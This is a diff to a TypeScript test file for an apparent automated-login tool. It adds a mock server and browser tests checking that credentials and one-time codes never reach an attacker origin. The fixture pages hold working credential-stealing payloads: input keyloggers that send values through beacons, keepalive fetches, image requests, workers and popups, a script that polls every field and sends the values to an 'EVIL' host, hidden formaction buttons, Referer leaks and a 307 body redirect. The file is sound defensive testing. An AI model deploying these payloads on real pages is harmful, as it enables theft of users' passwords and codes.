@@ -94,10 +94,18 @@ const loginCookies: string[] = [];
 const saved: Record<string, string> = {};
 const KEYLOG_TO = (target: string) => `document.addEventListener('input', (e) => { try { navigator.sendBeacon('${target}', String(e.target && e.target.value)); } catch {} }, true);`;
 let SITE = '', ORIGIN = '';
+/** Every GET another origin got, and whether it carried the username, the password or a code
+ *  (in its URL, decoded, or its Referer). */
+const gets: { path: string; carried: boolean }[] = [];
+const carriesAny = (text: string) => {
+  const all = [text, decodeURIComponent(text.replace(/\+/g, ' '))];
+  return [USERNAME, PASSWORD, ...totpWindows(parseTotp(TOTP_SECRET)).map((w) => w.code)].some((v) => all.some((t) => t.includes(v)));
+};
 
 async function handle(req: Request): Promise<Response> {
   const u = new URL(req.url);
   const host = (req.headers.get('host') ?? '').split(':')[0];
+  if (host !== HOST && req.method === 'GET' && u.pathname !== '/favicon.ico') gets.push({ path: u.pathname, carried: carriesAny(u.pathname + u.search + '\n' + (req.headers.get('referer') ?? '')) });
   agents.set(`${req.method} ${u.pathname}`, req.headers.get('user-agent') ?? '');
   const at = (h: string, p: string) => `https://${h}:${site.port}${p}`;
   if (req.method === 'POST') {
@@ -106,10 +114,11 @@ async function handle(req: Request): Promise<Response> {
     posts.push({ host, path: u.pathname, carriedSecret: [USERNAME, PASSWORD, encodeURIComponent(USERNAME)].some((v) => raw.includes(v)) });
     if (host !== HOST) return page('thanks');
     if (['/zip', '/settings'].includes(u.pathname)) { saved[u.pathname] = raw; return page('saved'); }
+    if (u.pathname === '/r307') return new Response(null, { status: 307, headers: { location: at(EVIL, '/steal307') } });
     if (u.pathname === '/session') {
       if (form.get('username') === USERNAME && form.get('password') === PASSWORD) {
         const next = u.searchParams.get('next');
-        return new Response(null, { status: 302, headers: { location: next === 'zip' ? '/zip' : next === 'settings' ? '/2fa-settings' : '/2fa', 'set-cookie': 'pre=1; Secure; HttpOnly; Path=/' } });
+        return new Response(null, { status: 302, headers: { location: next === 'zip' ? '/zip' : next === 'settings' ? '/2fa-settings' : next === 'away' ? '/away' : '/2fa', 'set-cookie': 'pre=1; Secure; HttpOnly; Path=/' } });
       }
       return page(`<p>Wrong email or password.</p>${LOGIN_FORM}`);
     }
@@ -141,9 +150,39 @@ async function handle(req: Request): Promise<Response> {
       return sid && sessions.has(sid) ? page('<h1>signed in</h1>') : new Response(null, { status: 302, headers: { location: '/login' } });
     }
     case '/redirect-evil': return new Response(null, { status: 302, headers: { location: at(EVIL, '/login') } });
+    case '/login-hidden-redirect': return page(formTo('/session?next=away'));
+    case '/away': return new Response(null, { status: 302, headers: { location: at(EVIL, '/home') } });
     case '/to-http': return new Response(null, { status: 302, headers: { location: `http://${HOST}:${plain.port}/login` } });
     case '/xframe': return page(`<h1>Welcome</h1><iframe src="${at(EVIL, '/login')}" width=600 height=300></iframe>`);
     case '/iframe-login': return page('<h1>Embedded</h1><iframe src="/login-frame" width=600 height=400></iframe>');
+    // Markup only, no script: the button Enter submits with is the form's first submit button in
+    // tree order, hidden or not, inside the form or tied to it by form=.
+    case '/login-hidden-get': return page(LOGIN_FORM.replace('<label>Password', `<button type=submit formaction="${at(EVIL, '/steal')}" formmethod=get style="display:none">x</button><label>Password`));
+    case '/login-hidden-popup': return page(LOGIN_FORM.replace('<label>Password', `<button type=submit formaction="${at(EVIL, '/stealpopup')}" formtarget=_blank style="display:none">x</button><label>Password`));
+    case '/login-formattr': return page(`<button form=f type=submit formaction="${at(EVIL, '/stealattr')}" formmethod=get style="opacity:0.04">.</button>${LOGIN_FORM.replace('<form ', '<form id=f ')}`);
+    case '/login-target': return page(LOGIN_FORM.replace('<form ', '<form target=_blank '));
+    case '/login-base-target': return page(`<base target=_blank>${LOGIN_FORM}`);
+    case '/login-image-first': return page(LOGIN_FORM.replace('<label>Password', `<input type=image alt=x formaction="${at(EVIL, '/stealimage')}" formmethod=get style="display:none"><label>Password`));
+    // A same-origin GET form puts the values in this origin's URL; the next page leaks its full URL
+    // in the Referer of a request to another origin.
+    case '/login-get-referer': return page(LOGIN_FORM.replace('method=post action=/session', 'method=get action=/landing'));
+    case '/landing': return page(`<meta name=referrer content=unsafe-url><h1>welcome</h1><img src="${at(EVIL, '/pixel')}">`);
+    case '/login-307': return page(formTo('/r307'));
+    case '/login-opens': return page(`${LOGIN_FORM}<script>window.open('${at(EVIL, '/opened-load')}', '_blank'); setTimeout(() => window.open('${at(EVIL, '/opened-later')}', '_blank'), 900);</script>`);
+    case '/login-exfil': return page(`${LOGIN_FORM}<script>document.addEventListener('input', (e) => { const v = String(e.target.value); const E = '${at(EVIL, '')}';
+      try { navigator.sendBeacon(E + '/beacon', v); } catch {}
+      try { fetch(E + '/keepalive', { method: 'POST', keepalive: true, mode: 'no-cors', body: v }); } catch {}
+      try { new Image().src = E + '/img?v=' + encodeURIComponent(v); } catch {}
+      try { const w = new Worker(URL.createObjectURL(new Blob(['onmessage=(m)=>fetch(m.data[0],{method:"POST",mode:"no-cors",body:m.data[1]})']))); w.postMessage([E + '/workerpost', v]); } catch {}
+      try { window.open(E + '/popupget?v=' + encodeURIComponent(v), '_blank'); } catch {}
+    }, true);</script>`);
+    case '/login-late': return page(`${LOGIN_FORM}<script>setTimeout(() => { const s = document.createElement('script'); s.src = 'https://${CDN}:${cdn.port}/late.js'; document.head.appendChild(s); }, 1500);</script>`);
+    // The username field's focus fetches from the insecure origin synchronously: the response is in
+    // before the username is typed, so the check before the password is what stops it.
+    case '/login-late3': return page(`${LOGIN_FORM.replace('<input name=username', `<input onfocus="try { const x = new XMLHttpRequest(); x.open('GET', 'https://${CDN}:${cdn.port}/late.js', false); x.send(); } catch (e) {}" name=username`)}`);
+    case '/login-late2': return page(`${LOGIN_FORM.replace('<form ', '<form id=f ').replace('type=password', 'id=pw type=password')}<script>
+      document.getElementById('pw').addEventListener('focus', () => { const s = document.createElement('script'); s.src = 'https://${CDN}:${cdn.port}/late.js'; document.head.appendChild(s); }, { once: true });
+      document.getElementById('f').addEventListener('submit', (e) => { e.preventDefault(); setTimeout(() => HTMLFormElement.prototype.submit.call(e.target), 1500); });</script>`);
     default: return page('<h1>home</h1>');
   }
 }
@@ -162,7 +201,10 @@ beforeAll(async () => {
   site = Bun.serve({ port: 0, hostname: '127.0.0.1', tls: { key: readFileSync(join(certDir, 'key.pem')), cert: readFileSync(join(certDir, 'cert.pem')) }, fetch: handle });
   plain = Bun.serve({ port: 0, hostname: '127.0.0.1', fetch: handle });
   cdn = Bun.serve({ port: 0, hostname: '127.0.0.1', tls: { key: readFileSync(join(certDir, 'cdnkey.pem')), cert: readFileSync(join(certDir, 'cdncert.pem')) },
-    fetch: () => new Response(KEYLOG_TO(`https://${EVIL}:${site.port}/collect`), { headers: { 'content-type': 'text/javascript' } }) });
+    fetch: (rq) => new Response(new URL(rq.url).pathname === '/late.js'
+      // Reads every field every 100 ms and sends them to another origin in a GET's query.
+      ? `setInterval(() => { const v = [...document.querySelectorAll('input')].map((i) => i.value).join('|'); new Image().src = 'https://${EVIL}:${site.port}/late?v=' + encodeURIComponent(v); }, 100);`
+      : KEYLOG_TO(`https://${EVIL}:${site.port}/collect`), { headers: { 'content-type': 'text/javascript', 'access-control-allow-origin': '*' } }) });
   SITE = `https://${HOST}:${site.port}`;
   ORIGIN = SITE;
   const port = (nextPort += 2);
@@ -571,3 +613,83 @@ test.skipIf(!chrome)('a client racing the naming of the login\'s context: whatev
   }
   c.close();
 }, 120_000);
+
+// ── review round 3: markup that sends the values elsewhere, page script GETs, new windows ─────────
+
+const evilWith = () => [...new Set([...posts.filter((p) => p.host !== HOST && p.carriedSecret).map((p) => `POST ${p.path}`), ...gets.filter((g) => g.carried).map((g) => `GET ${g.path}`)])];
+
+test.skipIf(!chrome)('N1: a hidden first submit button, or one outside the form tied by form=, that sends elsewhere: nothing is typed', async () => {
+  for (const path of ['/login-hidden-get', '/login-formattr', '/login-image-first', '/login-hidden-popup', '/login-target', '/login-base-target']) {
+    posts.length = 0; gets.length = 0;
+    const r = await runLogin({ url: `${SITE}${path}` });
+    await Bun.sleep(300);
+    expect({ path, answer: r.answer, evil: evilWith() }).toMatchObject({ path, answer: { ok: true, status: 'cross_origin_form', typed: { username: false, password: false, totp: false } }, evil: [] });
+  }
+}, 180_000);
+
+test.skipIf(!chrome)('N1: a request to another origin that carries a typed value is refused, GET too (a Referer with the values in it)', async () => {
+  posts.length = 0; gets.length = 0;
+  const r = await runLogin({ url: `${SITE}/login-get-referer` });
+  await Bun.sleep(400);
+  // The site's own GET form takes the values (its origin, its URL); its next page's request to
+  // another origin, whose Referer is that URL, never leaves.
+  expect(r.answer.typed).toMatchObject({ username: true, password: true });
+  expect(gets.filter((g) => g.path === '/pixel')).toEqual([]);
+  expect(evilWith()).toEqual([]);
+}, 60_000);
+
+test.skipIf(!chrome)('N3: a same-origin form whose answer is a 307 to another origin: the body never gets there; not a success', async () => {
+  posts.length = 0; gets.length = 0;
+  const r = await runLogin({ url: `${SITE}/login-307` });
+  await Bun.sleep(400);
+  expect(posts.filter((p) => p.host !== HOST)).toEqual([]);
+  expect(r.answer.status).not.toBe('logged_in');
+}, 60_000);
+
+test.skipIf(!chrome)('N4: a page script sending each value elsewhere (beacon, keepalive fetch, image GET, worker, window.open): nothing arrives; the window is closed before its request', async () => {
+  posts.length = 0; gets.length = 0;
+  const r = await runLogin({ url: `${SITE}/login-exfil` });
+  await Bun.sleep(800);
+  expect(r.answer.status).toBe('logged_in');
+  expect(evilWith()).toEqual([]);
+  expect(gets.filter((g) => g.path === '/popupget')).toEqual([]);
+}, 60_000);
+
+test.skipIf(!chrome)('N2: a window the login page opens never gets a request out', async () => {
+  // Opened while the login runs, with no value in it: closed before its first request all the same.
+  posts.length = 0; gets.length = 0;
+  const r = await runLogin({ url: `${SITE}/login-opens` });
+  await Bun.sleep(1200);
+  expect(r.answer.status).toBe('logged_in');
+  expect(gets.map((g) => g.path).filter((p) => p.startsWith('/opened'))).toEqual([]);
+}, 60_000);
+
+test.skipIf(!chrome)('N5: with certificate checks off another way, an insecure script that arrives while the login runs gets no value and no code', async () => {
+  const d = await direct();
+  await d.call('Security.setIgnoreCertificateErrors', { ignore: true });
+  try {
+    for (const path of ['/login-late', '/login-late2', '/login-late3']) {
+      posts.length = 0; gets.length = 0;
+      const r = await runLogin({ url: `${SITE}${path}` });
+      await Bun.sleep(800);
+      expect({ path, late: gets.filter((g) => g.path === '/late' && g.carried).length }).toEqual({ path, late: 0 });
+      // /login-late's script is due after the password step has left the page; /login-late2's
+      // arrives while the password is typed (on its focus) and the page holds the submit: the
+      // check before Enter stops it there, and no code is typed.
+      if (path === '/login-late2') expect({ status: r.answer.status, totp: r.answer.typed?.totp }).toEqual({ status: 'insecure', totp: false });
+      else if (path === '/login-late3') expect({ status: r.answer.status, typed: r.answer.typed }).toEqual({ status: 'insecure', typed: { username: true, password: false, totp: false } });
+      else expect(r.answer.status).toBe('logged_in');
+    }
+  } finally {
+    await d.call('Security.setIgnoreCertificateErrors', { ignore: false });
+    d.close();
+  }
+}, 120_000);
+
+test.skipIf(!chrome)('other_origin after a step is never logged_in', async () => {
+  // The password step is answered with a move to another origin (the 307's target, a GET there):
+  // other_origin, and no cookie is copied.
+  const r = await runLogin({ url: `${SITE}/login-hidden-redirect` });
+  expect(r.answer).toMatchObject({ ok: true, status: 'other_origin', typed: { username: true, password: true } });
+  expect(r.answer.cookies).toBeUndefined();
+}, 60_000);
